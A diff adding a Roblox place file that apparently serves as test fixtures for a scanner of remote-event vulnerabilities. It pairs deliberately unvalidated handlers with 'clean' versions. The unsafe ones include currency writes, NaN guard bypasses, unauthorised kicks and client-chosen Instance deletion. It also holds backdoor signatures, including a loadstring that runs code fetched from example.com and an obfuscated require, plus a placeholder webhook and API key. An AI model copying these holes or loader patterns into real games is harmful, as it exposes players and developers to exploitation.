@@ -1,0 +1,427 @@
+<roblox version="4">
+  <Item class="ServerScriptService" referent="0">
+    <Properties>
+      <string name="Name">ServerScriptService</string>
+    </Properties>
+    <Item class="Folder" referent="1">
+      <Properties>
+        <string name="Name">Game</string>
+      </Properties>
+      <Item class="Script" referent="2">
+        <Properties>
+          <string name="Name">abuse</string>
+          <token name="RunContext">0</token>
+          <string name="Source"><![CDATA[local Remotes = game:GetService("ReplicatedStorage").Remotes
+local DataStoreService = game:GetService("DataStoreService")
+local HttpService = game:GetService("HttpService")
+local Store = DataStoreService:GetDataStore("Saves")
+local Votes = {}
+
+-- unbounded loop
+Remotes.Spawn.OnServerEvent:Connect(function(player, count)
+	if typeof(count) ~= "number" then return end
+	for i = 1, count do
+		workspace.Coins:Clone()
+	end
+end)
+
+-- clamped: clean
+Remotes.SpawnSafe.OnServerEvent:Connect(function(player, count)
+	if typeof(count) ~= "number" then return end
+	count = math.clamp(count, 1, 10)
+	for i = 1, count do
+		workspace.Coins:Clone()
+	end
+end)
+
+-- unbounded allocation
+Remotes.Pad.OnServerEvent:Connect(function(player, n)
+	local s = string.rep("x", n)
+	return s
+end)
+
+-- raw relay to every client
+Remotes.Shout.OnServerEvent:Connect(function(player, text)
+	Remotes.Shout:FireAllClients(player, text)
+end)
+
+-- any DataStore key the client likes
+Remotes.Load.OnServerInvoke = function(player, slot)
+	return Store:GetAsync(slot)
+end
+
+-- key namespaced by the caller and slot checked: clean
+Remotes.LoadSafe.OnServerInvoke = function(player, slot)
+	if slot ~= "a" and slot ~= "b" then return nil end
+	return Store:GetAsync("p_" .. player.UserId .. "_" .. slot)
+end
+
+-- client-chosen table key
+Remotes.Vote.OnServerEvent:Connect(function(player, choice)
+	Votes[choice] = (Votes[choice] or 0) + 1
+end)
+
+-- client steers an outbound request
+Remotes.Fetch.OnServerInvoke = function(player, path)
+	return HttpService:GetAsync("https://api.example.com/" .. path)
+end
+
+-- path checked against a strict pattern: clean
+Remotes.FetchSafe.OnServerInvoke = function(player, path)
+	if typeof(path) ~= "string" or #path > 80 then return nil end
+	if not string.match(path, "^news/[%w%-]+%.json$") then return nil end
+	return HttpService:GetAsync("https://api.example.com/" .. path)
+end
+
+-- booleans made safe by comparison: clean
+Remotes.Toggle.OnServerEvent:Connect(function(player, on)
+	player:SetAttribute("Lights", on == true)
+end)
+
+-- suppressed on purpose
+Remotes.Debug.OnServerEvent:Connect(function(player, amount)
+	-- audit-ignore AE001 test place only
+	player.leaderstats.Cash.Value = amount
+end)
+]]></string>
+        </Properties>
+      </Item>
+      <Item class="Script" referent="3">
+        <Properties>
+          <string name="Name">backdoor</string>
+          <token name="RunContext">0</token>
+          <string name="Source">-- signatures that show up in infected free models
+local a = require(4712345678)
+local b = getfenv()["req" .. "uire"]
+local c = string.char(114, 101, 113, 117, 105, 114, 101)
+local d = require(tonumber("47" .. "12345678"))
+loadstring(game:GetService("HttpService"):GetAsync("https://example.com/x"))()
+game:GetService("InsertService"):LoadAsset(123456):Clone().Parent = workspace
+workspace.FilteringEnabled = false
+print(game.Players.LocalPlayer)
+if game.Players:GetPlayers()[1].Name == "Builderman" then end
+local owner = game.Players:GetPlayers()[1]
+if owner.Name == "SomeOwner" then end</string>
+        </Properties>
+      </Item>
+      <Item class="Script" referent="4">
+        <Properties>
+          <string name="Name">calls</string>
+          <token name="RunContext">0</token>
+          <string name="Source"><![CDATA[local Remotes = game:GetService("ReplicatedStorage").Remotes
+local Economy = require(script.Parent.Economy)
+local Analytics = require(game.ServerStorage.Vendor.Analytics)
+local Profiles = {}
+
+-- the sink is one call away, in this file
+local function grant(player, amount)
+	player.leaderstats.Gems.Value += amount
+end
+Remotes.Claim.OnServerEvent:Connect(function(player, amount)
+	grant(player, amount)
+end)
+
+-- the callee validates: clean
+local function grantChecked(player, amount)
+	if typeof(amount) ~= "number" or amount ~= amount or amount < 1 or amount > 10 then return end
+	player.leaderstats.Gems.Value += amount
+end
+Remotes.ClaimSafe.OnServerEvent:Connect(function(player, amount)
+	grantChecked(player, amount)
+end)
+
+-- handler passed by name
+local function onSell(player, itemId, price)
+	player.leaderstats.Coins.Value += price
+end
+Remotes.Sell.OnServerEvent:Connect(onSell)
+
+-- module the scan cannot see, with a name that moves currency
+Remotes.Tip.OnServerEvent:Connect(function(player, amount)
+	Economy.AddCoins(player, amount)
+end)
+
+-- module the scan cannot see, harmless name: informational only
+Remotes.Track.OnServerEvent:Connect(function(player, label)
+	Analytics.record(player, label)
+end)
+
+-- check, yield, then debit
+local function purchase(player, cost)
+	local data = Profiles[player]
+	if data.coins < cost then return false end
+	Economy:SaveAsync(player)
+	data.coins -= cost
+	return true
+end
+
+-- debit before yielding: clean
+local function purchaseSafe(player, cost)
+	local data = Profiles[player]
+	if data.coins < cost then return false end
+	data.coins -= cost
+	Economy:SaveAsync(player)
+	return true
+end
+
+-- the server waits on a client
+local function ask(player)
+	return Remotes.Confirm:InvokeClient(player)
+end
+]]></string>
+        </Properties>
+      </Item>
+      <Item class="Folder" referent="5">
+        <Properties>
+          <string name="Name">crossmodule</string>
+        </Properties>
+        <Item class="Script" referent="6">
+          <Properties>
+            <string name="Name">Rewards</string>
+            <token name="RunContext">0</token>
+            <string name="Source"><![CDATA[local Remotes = game:GetService("ReplicatedStorage").Remotes
+local Wallet = require(script.Parent.Wallet)
+
+-- the sink is in another module
+Remotes.Reward.OnServerEvent:Connect(function(player, amount)
+	Wallet.add(player, amount)
+end)
+
+-- that module validates: clean
+Remotes.RewardSafe.OnServerEvent:Connect(function(player, amount)
+	Wallet.addChecked(player, amount)
+end)
+]]></string>
+          </Properties>
+        </Item>
+        <Item class="ModuleScript" referent="7">
+          <Properties>
+            <string name="Name">Wallet</string>
+            <string name="Source"><![CDATA[local Wallet = {}
+
+function Wallet.add(player, amount)
+	player.leaderstats.Coins.Value += amount
+end
+
+function Wallet.addChecked(player, amount)
+	if typeof(amount) ~= "number" or amount ~= amount or amount < 0 or amount > 100 then
+		return
+	end
+	player.leaderstats.Coins.Value += amount
+end
+
+return Wallet
+]]></string>
+          </Properties>
+        </Item>
+      </Item>
+      <Item class="Script" referent="8">
+        <Properties>
+          <string name="Name">economy</string>
+          <token name="RunContext">0</token>
+          <string name="Source"><![CDATA[local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Remotes = ReplicatedStorage.Remotes
+local Shop = require(script.Parent.ShopData)
+
+-- direct currency write from a client number
+Remotes.GiveCash.OnServerEvent:Connect(function(player, amount)
+	player.leaderstats.Cash.Value += amount
+end)
+
+-- a type annotation is not a runtime check
+Remotes.SetLevel.OnServerEvent:Connect(function(player: Player, level: number)
+	player.leaderstats.Level.Value = level
+end)
+
+-- reject-style range guard: NaN is never rejected
+Remotes.Buy.OnServerEvent:Connect(function(player, itemId, qty)
+	local item = Shop.Items[itemId]
+	if not item then return end
+	if typeof(qty) ~= "number" or qty <= 0 or qty > 99 then return end
+	player.leaderstats.Coins.Value -= item.Price * qty
+end)
+
+-- same handler with NaN excluded: clean
+Remotes.BuySafe.OnServerEvent:Connect(function(player, itemId, qty)
+	local item = Shop.Items[itemId]
+	if not item then return end
+	if typeof(qty) ~= "number" or qty ~= qty or qty <= 0 or qty > 99 then return end
+	player.leaderstats.Coins.Value -= item.Price * qty
+end)
+
+-- integer check also excludes NaN: clean
+Remotes.BuyInt.OnServerEvent:Connect(function(player, itemId, qty)
+	local item = Shop.Items[itemId]
+	if not item then return end
+	if typeof(qty) ~= "number" or math.floor(qty) ~= qty or qty < 1 or qty > 99 then return end
+	player.leaderstats.Coins.Value -= item.Price * qty
+end)
+
+-- accept-style guard: NaN fails the condition, so it is clean
+Remotes.BuyAccept.OnServerEvent:Connect(function(player, itemId, qty)
+	local item = Shop.Items[itemId]
+	if item and typeof(qty) == "number" and qty > 0 and qty <= 99 then
+		player.leaderstats.Coins.Value -= item.Price * qty
+	end
+end)
+
+-- a field of a client table is unchecked even if the table is type-checked
+Remotes.Donate.OnServerEvent:Connect(function(player, data)
+	if typeof(data) ~= "table" then return end
+	player.leaderstats.Cash.Value -= data.amount
+end)
+
+-- field checked: clean
+Remotes.DonateSafe.OnServerEvent:Connect(function(player, data)
+	if typeof(data) ~= "table" then return end
+	if typeof(data.amount) ~= "number" or data.amount ~= data.amount then return end
+	if data.amount < 1 or data.amount > 500 then return end
+	player.leaderstats.Cash.Value -= data.amount
+end)
+
+-- varargs are client data too
+Remotes.Legacy.OnServerEvent:Connect(function(player, ...)
+	local kind, value = ...
+	player.leaderstats.Gems.Value = value
+end)
+]]></string>
+        </Properties>
+      </Item>
+      <Item class="Script" referent="9">
+        <Properties>
+          <string name="Name">instances</string>
+          <token name="RunContext">0</token>
+          <string name="Source"><![CDATA[local Players = game:GetService("Players")
+local Remotes = game:GetService("ReplicatedStorage").Remotes
+local Plots = {}
+local Admins = { [1] = true }
+
+-- client names the Instance to hurt
+Remotes.Damage.OnServerEvent:Connect(function(player, target, dmg)
+	if typeof(dmg) ~= "number" then return end
+	target.Humanoid:TakeDamage(math.clamp(dmg, 0, 50))
+end)
+
+-- client names the Instance to delete
+Remotes.Delete.OnServerEvent:Connect(function(player, part)
+	part:Destroy()
+end)
+
+-- property write on a client-supplied Instance
+Remotes.Paint.OnServerEvent:Connect(function(player, part, color)
+	if typeof(color) ~= "Color3" then return end
+	part.Color = color
+end)
+
+-- ownership checked: clean
+Remotes.DeleteOwned.OnServerEvent:Connect(function(player, part)
+	if typeof(part) ~= "Instance" or not part:IsDescendantOf(Plots[player]) then return end
+	part:Destroy()
+end)
+
+-- client picks which player to act on
+Remotes.Kick.OnServerEvent:Connect(function(player, targetName)
+	local target = Players:FindFirstChild(targetName)
+	if target then
+		target:Kick("removed")
+	end
+end)
+
+-- caller is authorized first: clean
+Remotes.AdminKick.OnServerEvent:Connect(function(player, targetName)
+	if not Admins[player.UserId] then return end
+	local target = Players:FindFirstChild(targetName)
+	if target then
+		target:Kick("removed")
+	end
+end)
+
+-- client chooses the class to create
+Remotes.Make.OnServerEvent:Connect(function(player, className)
+	local thing = Instance.new(className)
+	thing.Parent = workspace
+end)
+]]></string>
+        </Properties>
+      </Item>
+      <Item class="Script" referent="10">
+        <Properties>
+          <string name="Name">knit</string>
+          <token name="RunContext">0</token>
+          <string name="Source"><![CDATA[local Knit = require(game.ReplicatedStorage.Packages.Knit)
+local ShopService = Knit.CreateService({ Name = "ShopService", Client = {} })
+
+function ShopService.Client:Refund(player, amount)
+	player.leaderstats.Coins.Value += amount
+end
+
+function ShopService.Client:Equip(player, slot)
+	if slot ~= "Primary" and slot ~= "Secondary" then return end
+	player:SetAttribute("Slot", slot)
+end
+
+return ShopService
+]]></string>
+        </Properties>
+      </Item>
+      <Item class="Script" referent="11">
+        <Properties>
+          <string name="Name">notcode</string>
+          <token name="RunContext">0</token>
+          <string name="Source"><![CDATA[-- nothing in this file is code: every pattern below sits in a comment or string
+-- loadstring("print(1)")  require(123456789)  getfenv()
+--[[
+	remote.OnServerEvent:Connect(function(player, amount)
+		player.leaderstats.Cash.Value = amount
+	end)
+]]
+local help = "call loadstring(code) or require(4712345678) to load it"
+local doc = [[
+	workspace.FilteringEnabled = false
+	string.char(1, 2, 3, 4, 5, 6, 7, 8)
+]]
+local path = require("./sibling")
+local other = require(script.Parent.Module)
+return { help = help, doc = doc, path = path, other = other }
+]]></string>
+        </Properties>
+      </Item>
+      <Item class="LocalScript" referent="12">
+        <Properties>
+          <string name="Name">secrets</string>
+          <string name="Source">local player = game.Players.LocalPlayer
+local WEBHOOK = "https://discord.com/api/webhooks/123456789012345678/abcdefghijklmnopqrstuvwxyzABCDEF0123456789"
+local api_key = "k9f8e7d6c5b4a3928170fedcba987654"
+local title = "Welcome to the game, have fun out there"
+player.leaderstats.Coins.Value = 1000000</string>
+        </Properties>
+      </Item>
+      <Item class="Script" referent="13">
+        <Properties>
+          <string name="Name">tscompiled</string>
+          <token name="RunContext">0</token>
+          <string name="Source"><![CDATA[-- shape of roblox-ts output: guards are assigned to temporaries
+local Remotes = game:GetService("ReplicatedStorage").Remotes
+local store = {}
+
+Remotes.Save.OnServerEvent:Connect(function(p, k, v)
+	local _k = k
+	local _condition = not (type(_k) == "string")
+	if not _condition then
+		local _v = v
+		_condition = not (type(_v) == "string")
+		if not _condition then
+			_condition = #k > 64 or #v > 60000
+		end
+	end
+	if _condition then
+		return nil
+	end
+	store[p][k] = v
+end)
+]]></string>
+        </Properties>
+      </Item>
+    </Item>
+  </Item>
+</roblox>
